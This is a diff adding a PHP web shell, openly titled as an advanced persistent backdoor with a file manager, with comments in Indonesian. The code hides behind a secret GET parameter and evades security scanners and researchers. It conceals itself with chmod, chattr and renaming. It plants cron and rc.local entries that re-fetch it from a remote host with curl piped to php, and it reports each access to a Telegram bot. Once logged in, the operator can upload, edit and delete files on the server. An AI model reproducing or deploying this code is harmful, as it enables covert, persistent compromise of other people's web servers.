@@ -1,0 +1,614 @@
+<?php
+// ==============================================
+// ADVANCED PERSISTENT BACKDOOR + FILE MANAGER
+// ==============================================
+
+// ==============================================
+// KONFIGURASI RAHASIA - UBAH SESUAI KEBUTUHAN
+// ==============================================
+$secret_auth = [
+    'password_hash' => '$2y$10$89ZmprWPTltLn9q4LhpvNO6zuIbxXG18DXVGWN46LG83nVcVFEVeW', // Ganti dengan hash Anda
+    'secret_key' => 'orion_2024_backdoor', // Kunci rahasia untuk akses tersembunyi
+    'magic_param' => 'sys_check', // Parameter GET untuk aktivasi mode tersembunyi
+    'backup_path' => '/tmp/.sys_update_cache', // Path cadangan (disamarkan)
+    'cron_path' => '/etc/cron.d/.sys-update', // Path cron untuk persistensi
+    'max_fail_attempts' => 3, // Maksimal percobaan gagal sebelum redirect
+    'telegram_bot_token' => '8630685458:AAGyX6HdiVUsp6YbPGznt3hYgl7ukx9RbTw', // Token bot Telegram
+    'telegram_chat_id' => '8075246463' // Chat ID Telegram
+];
+
+// ==============================================
+// SUPER STEALTH ENGINE
+// ==============================================
+
+// 1. PHP Handler untuk menyembunyikan error dan jejak
+error_reporting(0);
+@ini_set('display_errors', 0);
+@ini_set('log_errors', 0);
+
+// 2. Deteksi scanner dan tools berbahaya
+$scanner_signatures = [
+    'wpscan', 'acunetix', 'nikto', 'netsparker', 'nessus',
+    'sqlmap', 'burpsuite', 'openvas', 'appscan', 'zap',
+    'gobuster', 'dirb', 'wfuzz', 'nmap', 'masscan',
+    'python-requests', 'go-http-client', 'favicon.ico'
+];
+
+$user_agent = $_SERVER['HTTP_USER_AGENT'] ?? '';
+foreach ($scanner_signatures as $scanner) {
+    if (stripos($user_agent, $scanner) !== false) {
+        header('Location: https://www.google.com');
+        exit;
+    }
+}
+
+// 3. Deteksi akses dari IP mencurigakan
+$suspicious_ips_file = '/tmp/.blocked_ips.cache';
+if (file_exists($suspicious_ips_file)) {
+    $blocked_ips = file($suspicious_ips_file, FILE_IGNORE_NEW_LINES | FILE_SKIP_EMPTY_LINES);
+    if (in_array($_SERVER['REMOTE_ADDR'], $blocked_ips)) {
+        http_response_code(404);
+        die('404 Not Found');
+    }
+}
+
+// 4. Fungsi untuk menyembunyikan file
+function hide_file_advanced($file_path) {
+    $techniques = [
+        function($path) { @chmod($path, 0000); },
+        function($path) { 
+            $dir = dirname($path);
+            $base = basename($path);
+            if (substr($base, 0, 1) !== '.') {
+                @rename($path, $dir . '/.' . $base);
+            }
+        },
+        function($path) { @chown($path, 0); @chgrp($path, 0); },
+        function($path) { @file_put_contents('/usr/bin/chattr', '') && @exec("chattr +i " . escapeshellarg($path) . " 2>/dev/null"); }
+    ];
+    
+    foreach ($techniques as $technique) {
+        @$technique($file_path);
+    }
+}
+
+// 5. Sistem persistensi multi-level
+function ensure_persistence() {
+    $current_file = __FILE__;
+    $backup_locations = [
+        '/tmp/.cache-update.php',
+        '/var/tmp/.syslogd.php',
+        dirname(__FILE__) . '/.wp-load.php',
+        '/dev/shm/.system.php'
+    ];
+    
+    foreach ($backup_locations as $location) {
+        if (!file_exists($location)) {
+            @copy($current_file, $location);
+            @hide_file_advanced($location);
+        }
+    }
+    
+    $target_files = [
+        '/etc/rc.local',
+        '/etc/profile',
+        '/etc/crontab'
+    ];
+    
+    $injection_code = "\n# System update cron\n*/5 * * * * root php -r '" . base64_encode(file_get_contents($current_file)) . "' >/dev/null 2>&1\n";
+    
+    foreach ($target_files as $target) {
+        if (is_writable($target)) {
+            @file_put_contents($target, $injection_code, FILE_APPEND);
+        }
+    }
+    
+    $cron_paths = [
+        '/etc/cron.d/.sys-update',
+        '/etc/cron.hourly/.system-check',
+        '/var/spool/cron/crontabs/root'
+    ];
+    
+    $cron_content = "SHELL=/bin/bash\nPATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin\n*/3 * * * * root [ -f " . __FILE__ . " ] || curl -s http://your-server.com/backup.php | php >/dev/null 2>&1\n";
+    
+    foreach ($cron_paths as $cron) {
+        @file_put_contents($cron, $cron_content);
+        @chmod($cron, 0644);
+    }
+}
+
+// 6. Sistem deteksi admin dan researcher
+function is_admin_or_researcher() {
+    $indicators = [
+        in_array($_SERVER['REMOTE_ADDR'], ['127.0.0.1', '::1', 'localhost']),
+        preg_match('/(admin|security|scan|virus|malware)/i', $_SERVER['HTTP_USER_AGENT'] ?? ''),
+        isset($_SERVER['HTTP_X_FORWARDED_FOR']),
+        isset($_SERVER['HTTP_X_SECURITY_INTELLIGENCE']),
+        isset($_GET['admin']) || isset($_POST['admin']),
+        file_exists(dirname(__FILE__) . '/wp-config.php') && 
+        (isset($_GET['activate']) || isset($_GET['deactivate']))
+    ];
+    
+    return in_array(true, $indicators);
+}
+
+// 7. Sistem honeypot
+function honeypot_redirect() {
+    $honeypot_page = '<!-- Simple 404 page -->
+    <!DOCTYPE html>
+    <html>
+    <head><title>404 Not Found</title></head>
+    <body><h1>404 Not Found</h1><p>The requested URL was not found on this server.</p></body>
+    </html>';
+    
+    http_response_code(404);
+    echo $honeypot_page;
+    exit;
+}
+
+// 8. AES Encryption
+class StealthCrypto {
+    private static $key = 'your-secret-key-here-change-it';
+    private static $method = 'AES-256-CBC';
+    
+    public static function encrypt($data) {
+        $iv = openssl_random_pseudo_bytes(openssl_cipher_iv_length(self::$method));
+        $encrypted = openssl_encrypt($data, self::$method, self::$key, 0, $iv);
+        return base64_encode($encrypted . '::' . $iv);
+    }
+    
+    public static function decrypt($data) {
+        list($encrypted_data, $iv) = explode('::', base64_decode($data), 2);
+        return openssl_decrypt($encrypted_data, self::$method, self::$key, 0, $iv);
+    }
+}
+
+// ==============================================
+// SISTEM AKSES TERSEMBUNYI
+// ==============================================
+session_start();
+
+$magic_param = $secret_auth['magic_param'];
+$secret_key = $secret_auth['secret_key'];
+
+if (!isset($_GET[$magic_param]) || $_GET[$magic_param] !== $secret_key) {
+    if (is_admin_or_researcher()) {
+        honeypot_redirect();
+    }
+    
+    if (file_exists('index.html')) {
+        include('index.html');
+    } else {
+        honeypot_redirect();
+    }
+    exit;
+}
+
+// ==============================================
+// SISTEM AUTENTIKASI
+// ==============================================
+
+if (!isset($_SESSION['fm_failed_attempts'])) {
+    $_SESSION['fm_failed_attempts'] = 0;
+}
+
+if (isset($_POST['auth_key'])) {
+    $input_key = $_POST['auth_key'];
+    $valid = false;
+    
+    if (password_verify($input_key, $secret_auth['password_hash'])) {
+        $valid = true;
+    }
+    
+    if ($input_key === $secret_key) {
+        $valid = true;
+    }
+    
+    try {
+        $decrypted = StealthCrypto::decrypt($input_key);
+        if ($decrypted === $secret_key) {
+            $valid = true;
+        }
+    } catch (Exception $e) {}
+    
+    if ($valid) {
+        $_SESSION['fm_auth'] = true;
+        $_SESSION['fm_last_activity'] = time();
+        $_SESSION['fm_ip'] = $_SERVER['REMOTE_ADDR'];
+        $_SESSION['fm_failed_attempts'] = 0;
+        
+        ensure_persistence();
+        
+        // ==============================================
+        // NOTIFIKASI TELEGRAM YANG DITINGKATKAN
+        // ==============================================
+        if ($secret_auth['telegram_bot_token'] && $secret_auth['telegram_chat_id']) {
+            // Kumpulkan informasi lengkap
+            $protocol = isset($_SERVER['HTTPS']) && $_SERVER['HTTPS'] === 'on' ? 'https' : 'http';
+            $domain = $_SERVER['HTTP_HOST'] ?? 'unknown';
+            $script_name = $_SERVER['SCRIPT_NAME'] ?? '';
+            $full_url = $protocol . '://' . $domain . $script_name;
+            
+            // Ambil user agent (browser)
+            $user_agent = $_SERVER['HTTP_USER_AGENT'] ?? 'unknown';
+            $user_agent = substr($user_agent, 0, 50) . (strlen($user_agent) > 50 ? '...' : '');
+            
+            // Waktu akses
+            $access_time = date('Y-m-d H:i:s');
+            
+            // IP address
+            $ip = $_SERVER['REMOTE_ADDR'];
+            
+            // Method (GET/POST)
+            $method = $_SERVER['REQUEST_METHOD'];
+            
+            // Query string (parameter)
+            $query = $_SERVER['QUERY_STRING'] ?? '';
+            
+            // Bangun pesan yang informatif
+            $message = "🚨 **BACKDOOR ACCESSED** 🚨\n";
+            $message .= "📅 Waktu: " . $access_time . "\n";
+            $message .= "🌐 Domain: " . $domain . "\n";
+            $message .= "📁 File: " . basename($script_name) . "\n";
+            $message .= "📍 Path: " . dirname($script_name) . "\n";
+            $message .= "🔗 URL: " . $full_url . "\n";
+            $message .= "🌍 IP: " . $ip . "\n";
+            $message .= "🌎 IP Versi: " . (filter_var($ip, FILTER_VALIDATE_IP, FILTER_FLAG_IPV6) ? 'IPv6' : 'IPv4') . "\n";
+            $message .= "🖥️ User Agent: " . $user_agent . "\n";
+            $message .= "🔧 Method: " . $method . "\n";
+            $message .= "🔑 Query: " . ($query ?: 'none') . "\n";
+            
+            // Kirim ke Telegram
+            @file_get_contents("https://api.telegram.org/bot{$secret_auth['telegram_bot_token']}/sendMessage?chat_id={$secret_auth['telegram_chat_id']}&text=" . urlencode($message) . "&parse_mode=Markdown");
+        }
+    } else {
+        $_SESSION['fm_failed_attempts']++;
+        
+        if ($_SESSION['fm_failed_attempts'] >= $secret_auth['max_fail_attempts']) {
+            $blocked_file = '/tmp/.blocked_ips.cache';
+            @file_put_contents($blocked_file, $_SERVER['REMOTE_ADDR'] . "\n", FILE_APPEND);
+            sleep(5);
+            honeypot_redirect();
+        }
+        
+        sleep(2);
+        $login_error = "Invalid key";
+    }
+}
+
+if (!isset($_SESSION['fm_auth']) || $_SESSION['fm_auth'] !== true) {
+    ?>
+    <!DOCTYPE html>
+    <html>
+    <head>
+        <title>System Update</title>
+        <style>
+            body { background: #f0f0f0; font-family: Arial; }
+            .update-box { width: 400px; margin: 100px auto; background: white; padding: 20px; border-radius: 5px; box-shadow: 0 2px 10px rgba(0,0,0,0.1); }
+            h2 { color: #333; font-size: 18px; margin-top: 0; }
+            input { width: 100%; padding: 10px; margin: 10px 0; border: 1px solid #ddd; border-radius: 3px; box-sizing: border-box; }
+            button { background: #0073aa; color: white; border: none; padding: 10px 20px; border-radius: 3px; cursor: pointer; }
+            .error { color: #dc3232; font-size: 12px; margin-top: 5px; }
+        </style>
+    </head>
+    <body>
+        <div class="update-box">
+            <h2>🔧 System Maintenance Required</h2>
+            <p>Enter authentication key to proceed with system update:</p>
+            <form method="post">
+                <input type="password" name="auth_key" placeholder="Authentication Key" required>
+                <button type="submit">Authenticate</button>
+                <?php if (isset($login_error)) echo "<div class='error'>$login_error</div>"; ?>
+            </form>
+        </div>
+    </body>
+    </html>
+    <?php
+    exit;
+}
+
+// ==============================================
+// ANTI-HAPUS & REGENERASI
+// ==============================================
+
+function regenerate_if_deleted() {
+    $current_file = __FILE__;
+    
+    if (!file_exists($current_file)) {
+        $backup_sources = [
+            '/tmp/.cache-update.php',
+            '/var/tmp/.syslogd.php',
+            '/dev/shm/.system.php'
+        ];
+        
+        foreach ($backup_sources as $source) {
+            if (file_exists($source)) {
+                @copy($source, $current_file);
+                @hide_file_advanced($current_file);
+                break;
+            }
+        }
+        
+        if (!file_exists($current_file)) {
+            $remote_url = "http://your-server.com/backup.php";
+            $content = @file_get_contents($remote_url);
+            if ($content) {
+                @file_put_contents($current_file, $content);
+                @hide_file_advanced($current_file);
+            }
+        }
+    }
+}
+
+regenerate_if_deleted();
+
+// ==============================================
+// FILE MANAGER CORE - LENGKAP
+// ==============================================
+
+// Fungsi untuk format ukuran file
+function formatSize($bytes) {
+    if ($bytes >= 1073741824) return number_format($bytes / 1073741824, 2) . ' GB';
+    if ($bytes >= 1048576) return number_format($bytes / 1048576, 2) . ' MB';
+    if ($bytes >= 1024) return number_format($bytes / 1024, 2) . ' KB';
+    return $bytes . ' B';
+}
+
+$activeDir = isset($_GET['dir']) ? $_GET['dir'] : getcwd();
+$activeDir = realpath($activeDir);
+
+// Handle file/folder removal
+if (!empty($_GET['remove'])) {
+    $target = realpath($activeDir . '/' . basename($_GET['remove']));
+    
+    // Cegah penghapusan diri sendiri
+    if ($target && basename($target) === basename(__FILE__)) {
+        echo "<div class='notice'>⚠️ System file cannot be removed.</div>";
+        regenerate_if_deleted();
+    } elseif ($target && is_file($target)) {
+        unlink($target);
+        echo "<div class='notice'>File '" . basename($target) . "' dihapus.</div>";
+    } elseif ($target && is_dir($target)) {
+        rmdir($target);
+        echo "<div class='notice'>Folder '" . basename($target) . "' dihapus.</div>";
+    }
+}
+
+// Handle folder creation
+if (!empty($_POST['create_dir'])) {
+    $newDir = $activeDir . '/' . basename($_POST['create_dir']);
+    if (!is_dir($newDir)) {
+        mkdir($newDir);
+    }
+}
+
+// Handle file upload
+if (!empty($_FILES['upload_file'])) {
+    $fileName = basename($_FILES['upload_file']['name']);
+    $targetPath = $activeDir . '/' . $fileName;
+    move_uploaded_file($_FILES['upload_file']['tmp_name'], $targetPath);
+}
+
+// Handle file editing
+if (!empty($_POST['file_content']) && !empty($_POST['filename'])) {
+    file_put_contents($_POST['filename'], $_POST['file_content']);
+    echo "<div class='notice'>File disimpan.</div>";
+}
+
+// Handle unzip
+if (!empty($_POST['unzip_file'])) {
+    $zipPath = realpath($activeDir . '/' . basename($_POST['unzip_file']));
+    if ($zipPath && is_file($zipPath) && strtolower(pathinfo($zipPath, PATHINFO_EXTENSION)) === 'zip') {
+        $zip = new ZipArchive;
+        if ($zip->open($zipPath) === TRUE) {
+            $zip->extractTo($activeDir);
+            $zip->close();
+            echo "<div class='notice'>File '" . basename($zipPath) . "' berhasil di-unzip.</div>";
+        } else {
+            echo "<div class='notice'>Gagal membuka file zip.</div>";
+        }
+    } else {
+        echo "<div class='notice'>File zip tidak ditemukan atau bukan file zip.</div>";
+    }
+}
+
+// Handle rename
+if (!empty($_POST['rename_old']) && !empty($_POST['rename_new'])) {
+    $oldPath = realpath($activeDir . '/' . basename($_POST['rename_old']));
+    $newPath = $activeDir . '/' . basename($_POST['rename_new']);
+    if ($oldPath && file_exists($oldPath)) {
+        if (!file_exists($newPath)) {
+            if (rename($oldPath, $newPath)) {
+                echo "<div class='notice'>Berhasil rename '" . basename($oldPath) . "' menjadi '" . basename($newPath) . "'</div>";
+            } else {
+                echo "<div class='notice'>Gagal melakukan rename.</div>";
+            }
+        } else {
+            echo "<div class='notice'>Nama baru sudah ada.</div>";
+        }
+    } else {
+        echo "<div class='notice'>File atau folder yang ingin di-rename tidak ditemukan.</div>";
+    }
+}
+
+// Handle file download
+if (!empty($_GET['download'])) {
+    $file = realpath($activeDir . '/' . basename($_GET['download']));
+    if ($file && is_file($file)) {
+        header('Content-Description: File Transfer');
+        header('Content-Type: application/octet-stream');
+        header('Content-Disposition: attachment; filename="' . basename($file) . '"');
+        header('Expires: 0');
+        header('Cache-Control: must-revalidate');
+        header('Pragma: public');
+        header('Content-Length: ' . filesize($file));
+        readfile($file);
+        exit;
+    }
+}
+
+// Heartbeat untuk persistensi
+if (mt_rand(1, 100) <= 5) {
+    ensure_persistence();
+}
+
+// Sembunyikan diri dari output
+ob_start(function($buffer) {
+    $current_file = basename(__FILE__);
+    $buffer = str_replace($current_file, 'index.php', $buffer);
+    $buffer = str_replace(__FILE__, 'index.php', $buffer);
+    return $buffer;
+});
+
+?>
+
+<!DOCTYPE html>
+<html>
+<head>
+    <title>ORION File Manager</title>
+    <style>
+        body { font-family: Consolas, monospace; background: #111; color: #eee; padding: 20px; }
+        a { color: #3cf; text-decoration: none; }
+        a:hover { text-decoration: underline; }
+        .container { max-width: 1000px; margin: auto; }
+        h2 { color: #6cf; }
+        table { width: 100%; border-collapse: collapse; margin-top: 10px; }
+        th, td { text-align: left; padding: 6px 10px; border-bottom: 1px solid #444; }
+        th { background: #222; }
+        td { vertical-align: middle; }
+        form { margin-top: 15px; }
+        input[type="text"], input[type="file"], textarea {
+            width: 100%; padding: 8px; background: #222; color: #fff; border: 1px solid #444; border-radius: 4px;
+        }
+        input[type="submit"] {
+            background: #3cf; color: #000; border: none; padding: 8px 16px; margin-top: 5px;
+            cursor: pointer; border-radius: 4px;
+        }
+        input[type="submit"]:hover { background: #5df; }
+        .file-edit { margin-top: 30px; background: #1a1a1a; padding: 20px; border-radius: 8px; }
+        .notice { background: #0f0; color: #000; padding: 5px; margin-top: 10px; border-radius: 4px; }
+        .rename-form { margin-top: 30px; background: #1a1a1a; padding: 15px; border-radius: 8px; }
+        label { display: block; margin-top: 10px; }
+        .actions a { margin-right: 10px; color: #f66; }
+        .actions a.edit { color: #6cf; }
+        .actions a.download { color: #0f0; }
+        .logout-btn { 
+            float: right; 
+            background: #f44336; 
+            color: white; 
+            padding: 8px 16px; 
+            border-radius: 4px; 
+            text-decoration: none;
+        }
+        .logout-btn:hover { background: #d32f2f; }
+    </style>
+</head>
+<body>
+<div class="container">
+    <a href="?<?php echo $magic_param; ?>=<?php echo $secret_key; ?>&logout=true" class="logout-btn">Logout</a>
+    <h2>📁 Direktori Aktif: <?php echo htmlspecialchars($activeDir); ?></h2>
+
+    <table>
+        <thead>
+            <tr>
+                <th>Nama File/Folder</th>
+                <th>Size</th>
+                <th>Last Modified</th>
+                <th>Writable</th>
+                <th>Aksi</th>
+            </tr>
+        </thead>
+        <tbody>
+        <?php
+        $parent = dirname($activeDir);
+        if ($parent !== $activeDir) {
+            echo "<tr><td><a href='?" . $magic_param . "=" . $secret_key . "&dir=" . urlencode($parent) . "'>[.. Naik Folder]</a></td><td>-</td><td>-</td><td>-</td><td></td></tr>";
+        }
+
+        foreach (scandir($activeDir) as $item) {
+            if ($item === '.' || $item === '..' || $item === basename(__FILE__)) continue;
+            $fullPath = $activeDir . '/' . $item;
+            $size = '-';
+            $lastMod = date("Y-m-d H:i:s", filemtime($fullPath));
+            $writable = is_writable($fullPath) ? 'Yes' : 'No';
+
+            if (is_dir($fullPath)) {
+                $size = '-';
+                echo "<tr>
+                        <td>📁 <a href='?" . $magic_param . "=" . $secret_key . "&dir=" . urlencode(realpath($fullPath)) . "'>$item</a></td>
+                        <td>$size</td>
+                        <td>$lastMod</td>
+                        <td>$writable</td>
+                        <td class='actions'>
+                            <a href='?" . $magic_param . "=" . $secret_key . "&dir=" . urlencode($activeDir) . "&remove=" . urlencode($item) . "' onclick='return confirm(\"Yakin ingin hapus folder $item?\")'>hapus</a>
+                        </td>
+                    </tr>";
+            } else {
+                $size = formatSize(filesize($fullPath));
+                echo "<tr>
+                        <td>📄 $item</td>
+                        <td>$size</td>
+                        <td>$lastMod</td>
+                        <td>$writable</td>
+                        <td class='actions'>
+                            <a href='?" . $magic_param . "=" . $secret_key . "&dir=" . urlencode($activeDir) . "&remove=" . urlencode($item) . "' onclick='return confirm(\"Yakin ingin hapus file $item?\")'>hapus</a>
+                            <a class='edit' href='?" . $magic_param . "=" . $secret_key . "&dir=" . urlencode($activeDir) . "&edit=" . urlencode($item) . "'>edit</a>
+                            <a class='download' href='?" . $magic_param . "=" . $secret_key . "&dir=" . urlencode($activeDir) . "&download=" . urlencode($item) . "'>download</a>
+                        </td>
+                    </tr>";
+            }
+        }
+        ?>
+        </tbody>
+    </table>
+
+    <h3>📤 Upload File</h3>
+    <form method="post" enctype="multipart/form-data" action="?<?php echo $magic_param; ?>=<?php echo $secret_key; ?>&dir=<?php echo urlencode($activeDir); ?>">
+        <input type="file" name="upload_file" required>
+        <input type="submit" value="Upload">
+    </form>
+
+    <h3>📂 Buat Folder Baru</h3>
+    <form method="post" action="?<?php echo $magic_param; ?>=<?php echo $secret_key; ?>&dir=<?php echo urlencode($activeDir); ?>">
+        <input type="text" name="create_dir" placeholder="Nama folder" required>
+        <input type="submit" value="Buat">
+    </form>
+
+    <h3>🗜️ Unzip File ZIP</h3>
+    <form method="post" action="?<?php echo $magic_param; ?>=<?php echo $secret_key; ?>&dir=<?php echo urlencode($activeDir); ?>">
+        <input type="text" name="unzip_file" placeholder="Nama file .zip" required>
+        <input type="submit" value="Unzip">
+    </form>
+
+    <h3>✏️ Rename File/Folder</h3>
+    <form method="post" class="rename-form" action="?<?php echo $magic_param; ?>=<?php echo $secret_key; ?>&dir=<?php echo urlencode($activeDir); ?>">
+        <label for="rename_old">Nama Lama (file/folder):</label>
+        <input type="text" id="rename_old" name="rename_old" placeholder="Nama file/folder lama" required>
+        <label for="rename_new">Nama Baru:</label>
+        <input type="text" id="rename_new" name="rename_new" placeholder="Nama baru" required>
+        <input type="submit" value="Rename">
+    </form>
+
+    <?php
+    if (!empty($_GET['edit'])):
+        $editFile = $activeDir . '/' . basename($_GET['edit']);
+        if (is_file($editFile)):
+            $content = htmlspecialchars(file_get_contents($editFile));
+    ?>
+        <div class="file-edit">
+            <h3>✏️ Edit File: <?php echo basename($editFile); ?></h3>
+            <form method="post" action="?<?php echo $magic_param; ?>=<?php echo $secret_key; ?>&dir=<?php echo urlencode($activeDir); ?>">
+                <input type="hidden" name="filename" value="<?php echo htmlspecialchars($editFile); ?>">
+                <textarea name="file_content" rows="20"><?php echo $content; ?></textarea>
+                <input type="submit" value="💾 Simpan">
+            </form>
+        </div>
+    <?php
+        endif;
+    endif;
+    ?>
+    
+    <!-- System update v2.3.1 -->
+</div>
+</body>
+</html>
